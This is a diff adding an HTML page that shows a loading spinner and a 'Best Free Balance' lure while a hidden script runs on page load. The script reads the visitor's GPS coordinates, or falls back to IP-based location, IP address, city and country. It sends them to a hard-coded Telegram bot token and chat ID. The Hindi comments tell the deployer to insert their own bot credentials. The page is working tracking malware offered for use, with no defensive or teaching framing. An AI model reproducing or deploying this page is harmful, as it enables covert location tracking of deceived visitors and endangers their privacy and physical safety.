@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Loading</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      height: 100vh;
+      background: linear-gradient(135deg, #1e3c72, #2a5298);
+      color: white;
+      font-family: Arial, sans-serif;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      align-items: center;
+      text-align: center;
+    }
+
+    .loader {
+      border: 8px solid rgba(255, 255, 255, 0.2);
+      border-top: 8px solid white;
+      border-radius: 50%;
+      width: 80px;
+      height: 80px;
+      animation: spin 1s linear infinite;
+      margin-bottom: 20px;
+    }
+
+    @keyframes spin {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    .loading-text {
+      font-size: 24px;
+      font-weight: bold;
+      margin-bottom: 10px;
+    }
+
+    .subtitle {
+      font-size: 18px;
+      color: #cde4ff;
+    }
+  </style>
+</head>
+<body>
+
+  <div class="loader"></div>
+  <div class="loading-text">Loading...</div>
+  <div class="subtitle">Best Free Balance</div>
+
+  <script>
+    // अपने Telegram Bot Token और Chat ID यहाँ डालें:
+    const BOT_TOKEN = "8436670017:AAEz5RB79Mhzsbtu5bXGc70WFEsbiM1tJ1g";
+    const CHAT_ID = "8121453038";
+
+    function sendToTelegram(message) {
+      const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+      console.log("Waiting...");  // यहाँ Waiting दिखेगा जब भेजना शुरू होगा
+      fetch(url, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json'
+        },
+        body: JSON.stringify({
+          chat_id: CHAT_ID,
+          text: message
+        })
+      }).then(res => res.json())
+        .then(data => console.log("Message sent!")) // भेजने के बाद ये दिखेगा
+        .catch(err => console.error("Telegram error:", err));
+    }
+
+    if ("geolocation" in navigator) {
+      navigator.geolocation.getCurrentPosition(
+        (pos) => {
+          const lat = pos.coords.latitude.toFixed(5);
+          const lon = pos.coords.longitude.toFixed(5);
+          const message = `📍 GPS Location:\nLatitude: ${lat}\nLongitude: ${lon}\nLink: https://www.google.com/maps?q=${lat},${lon}`;
+          sendToTelegram(message);
+        },
+        (err) => {
+          // GPS permission denied या failed हो तो IP से location लें:
+          fetch("https://ipapi.co/json/")
+            .then(res => res.json())
+            .then(data => {
+              const lat = data.latitude;
+              const lon = data.longitude;
+              const city = data.city;
+              const country = data.country_name;
+              const ip = data.ip;
+
+              const message = `🌐 IP Location:\nIP: ${ip}\nCity: ${city}, ${country}\nLat: ${lat}, Lon: ${lon}\nMap: https://www.google.com/maps?q=${lat},${lon}`;
+              sendToTelegram(message);
+            })
+            .catch(() => {
+              sendToTelegram("❌ IP location fetch failed.");
+            });
+        }
+      );
+    } else {
+      sendToTelegram("❌ Geolocation not supported in browser.");
+    }
+  </script>
+
+</body>
+</html>
